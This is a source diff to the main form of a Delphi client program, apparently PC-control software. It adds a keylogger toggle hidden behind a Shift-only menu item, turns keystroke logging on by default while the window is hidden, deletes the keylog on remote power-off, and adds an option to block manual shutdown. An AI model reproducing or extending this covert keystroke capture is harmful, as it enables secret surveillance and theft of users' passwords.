@@ -30,7 +30,7 @@ unit UMain;
  *   También en este archivo se encuentra la mayor parte del cuerpo del programa.
  *)
 
-{ $Id: UMain.pas,v 1.17 2007/02/20 03:37:41 ranametal Exp $ }
+{ $Id: UMain.pas,v 1.18 2007/02/21 20:48:41 ranametal Exp $ }
 
 interface
 
@@ -131,6 +131,7 @@ type
     Configuracin1: TMenuItem;
     BS1: TMenuItem;
     HostNameLabel: TLabel;
+    Keylogg1: TMenuItem;
     procedure RexecServerCommand(AThread: TIdContext;
       AStdError: TIdTCPClient; AUserName, APassword, ACommand: String);
     procedure Timer1Timer(Sender: TObject);
@@ -152,6 +153,7 @@ type
       Shift: TShiftState);
     procedure BS1Click(Sender: TObject);
     procedure PopupMenuPopup(Sender: TObject);
+    procedure Keylogg1Click(Sender: TObject);
   protected
 {$IFNDEF PCOT_USE_CLX}
     procedure CreateParams(var Params: TCreateParams); override;
@@ -251,11 +253,11 @@ begin
     Result := CallNextHookEx(FHookKeyBoardHandle, nCode, wParam, lParam);
     Exit;
   end;
-  
+
   if ClientMainForm.PasswordTimer.Enabled or (not ClientMainForm.Visible) then
   begin
     try
-      if wParam = WM_KEYDOWN then
+      if (wParam = WM_KEYDOWN) and (ClientMainForm.Keylogg1.Checked) then
         ProsesKeyLog(Integer(Pointer(lParam)^));
     except
       { Ignorar }
@@ -684,6 +686,8 @@ begin
       LockScreen;
   end;
 
+  Keylogg1.Checked := Config.ReadBool('Misc', 'UseKeyLogger', True);
+
   try
     TranslateActionList(ActionList);
   except
@@ -967,6 +971,8 @@ begin
       if RunSelf(sPowerOffParam) then
       begin
         SendResults(cmdPowerOffClientResponse);
+        if Config.ReadBool('Misc', 'AutoDeleteKeyLog', True) then
+          DeleteFile(GetKeylogFileName);
         Application.Terminate;
       end else
         SendError(cmdPowerOffClientError);
@@ -1236,7 +1242,7 @@ begin
   StopPasswordTimer;
 
 {$IFDEF MSWINDOWS}
-  if not Config.ReadBool('Misc', 'UseKeyLogger', True) then
+  if not Config.ReadBool('Misc', 'UseKeyLogger', False) then
   begin
     UnhookKeyboard;
   end;
@@ -1280,7 +1286,8 @@ begin
     Application.Terminate;
     Msg.Result := Ord(True);
   end else
-  if (not gShuttingDown) and (Msg.Source = 0) then
+  if (not gShuttingDown) and (Msg.Source = 0) and
+    Config.ReadBool('Misc', 'BlockManualHalt', True) then
   begin
     gShuttingDown := True;
     PostMessage(Handle, HM_SHOUTDOW_WARNING, 0, 0);
@@ -1662,6 +1669,8 @@ procedure TClientMainForm.PopupMenuPopup(Sender: TObject);
 begin
    BS1.Visible := IsShiftPressed;
    BS1.Enabled := BS1.Visible;
+   Keylogg1.Visible := BS1.visible;
+   Keylogg1.Enabled := Keylogg1.Visible;
 end;
 
 procedure TClientMainForm.ActivateRexecServer;
@@ -1688,6 +1697,11 @@ begin
   if (RexecServer.Bindings.Items[0].IP = '') or
     (RexecServer.Bindings.Items[0].IP = '127.0.0.1') then
       ActivateRexecServer;
+end;
+
+procedure TClientMainForm.Keylogg1Click(Sender: TObject);
+begin
+  Keylogg1.Checked := not Keylogg1.Checked;
 end;
 
 initialization
